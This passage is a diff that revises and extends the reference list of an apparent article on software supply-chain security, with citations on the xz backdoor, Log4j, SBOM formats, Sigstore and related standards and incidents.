 [5] Birsan, A. *Dependency Confusion: How I Hacked Into Apple, Microsoft and Dozens of Other Companies* (2021) [https://medium.com/@alex.birsan/dependency-confusion-how-i-hacked-into-apple-microsoft-and-dozens-of-other-companies-4eec69d20b82](https://medium.com/@alex.birsan/dependency-confusion-how-i-hacked-into-apple-microsoft-and-dozens-of-other-companies-4eec69d20b82)
 [6] Freund, A. *oss-security: backdoor in upstream xz/liblzma leading to ssh server compromise (CVE-2024-3094)* (2024) [https://www.openwall.com/lists/oss-security/2024/03/29/4](https://www.openwall.com/lists/oss-security/2024/03/29/4)
 [7] Cox, R. *Timeline of the xz open source attack* (2024) [https://research.swtch.com/xz-timeline](https://research.swtch.com/xz-timeline)
@@ -455,14 +455,17 @@ spec:
 [15] CISA & Cyber Safety Review Board (CSRB). *Review of the December 2021 Log4j Event (CVE-2021-44228)* (2022) [https://www.cisa.gov/resources-tools/resources/csrb-review-december-2021-log4j-event](https://www.cisa.gov/resources-tools/resources/csrb-review-december-2021-log4j-event)
 [16] NTIA. *The Minimum Elements For a Software Bill of Materials (SBOM)* (2021) [https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom](https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom)
 [17] OWASP Foundation / Ecma International. *CycloneDX v1.6 Specification (ECMA-424)* (2024) [https://cyclonedx.org/specification/overview/](https://cyclonedx.org/specification/overview/)
-[18] Linux Foundation. *System Package Data Exchange (SPDX) Specification v2.3 (ISO/IEC 5962:2021)* (2022) [https://spdx.github.io/spdx-spec/v2.3/](https://spdx.github.io/spdx-spec/v2.3/)
-[19] CISA SBOM Working Group & OpenVEX. *Vulnerability Exploitability eXchange (VEX) Use Cases & OpenVEX Specification* (2023) [https://github.com/openvex/spec](https://github.com/openvex/spec)
+[18] Linux Foundation. *The Software Package Data Exchange (SPDX) Specification v2.3* (2022；ISO/IEC 5962:2021 对应 v2.2.1) [https://spdx.github.io/spdx-spec/v2.3/](https://spdx.github.io/spdx-spec/v2.3/)
+[19] OpenVEX Project. *OpenVEX Specification* (2023) [https://github.com/openvex/spec](https://github.com/openvex/spec)
 [20] Newman, Z., Meyers, J. S., & Torres-Arias, S. *Sigstore: Software Signing for Everybody* (ACM CCS, 2022) [https://dl.acm.org/doi/10.1145/3548606.3560596](https://dl.acm.org/doi/10.1145/3548606.3560596)
-[21] Sigstore Documentation (CNCF). *Signing Containers Overview: Cosign Keyless Signing, Fulcio Short-Lived CA, and Rekor Transparency Log* (2025) [https://docs.sigstore.dev/cosign/signing/overview/](https://docs.sigstore.dev/cosign/signing/overview/)
+[21] Sigstore Documentation (OpenSSF). *Cosign Signing Overview* (2025) [https://docs.sigstore.dev/cosign/signing/overview/](https://docs.sigstore.dev/cosign/signing/overview/)
 [22] Laurie, B., Langley, A., & Kasper, E. *RFC 6962: Certificate Transparency & Merkle Hash Trees* (2013) [https://datatracker.ietf.org/doc/html/rfc6962](https://datatracker.ietf.org/doc/html/rfc6962)
 [23] The Update Framework (TUF, CNCF). *TUF Specification: Compromise-Resilient Trust Root Distribution* (2024) [https://theupdateframework.github.io/specification/latest/](https://theupdateframework.github.io/specification/latest/)
 [24] OpenContainers Initiative (OCI). *OCI Distribution & Image Specification v1.1: Content-Addressable Digests and Referrers API* (2024) [https://github.com/opencontainers/distribution-spec/blob/main/spec.md](https://github.com/opencontainers/distribution-spec/blob/main/spec.md)
 [25] Sigstore Project / Kyverno. *Kubernetes Admission Image Verification: policy-controller & Kyverno VerifyImages* (2024) [https://docs.sigstore.dev/policy-controller/overview/](https://docs.sigstore.dev/policy-controller/overview/)
+[26] SolarWinds Corporation. *Form 8-K Current Report* (2020-12-14) [https://www.sec.gov/Archives/edgar/data/1739942/000162828020017451/swi-20201214.htm](https://www.sec.gov/Archives/edgar/data/1739942/000162828020017451/swi-20201214.htm)
+[27] HashiCorp. *HCSEC-2021-12: Codecov Security Event and HashiCorp GPG Key Exposure* (2021-04-22) [https://discuss.hashicorp.com/t/hcsec-2021-12-codecov-security-event-and-hashicorp-gpg-key-exposure/23512](https://discuss.hashicorp.com/t/hcsec-2021-12-codecov-security-event-and-hashicorp-gpg-key-exposure/23512)
+[28] Sigstore Documentation (OpenSSF). *Timestamps* (2025) [https://docs.sigstore.dev/cosign/verifying/timestamps/](https://docs.sigstore.dev/cosign/verifying/timestamps/)
 
 ---
 
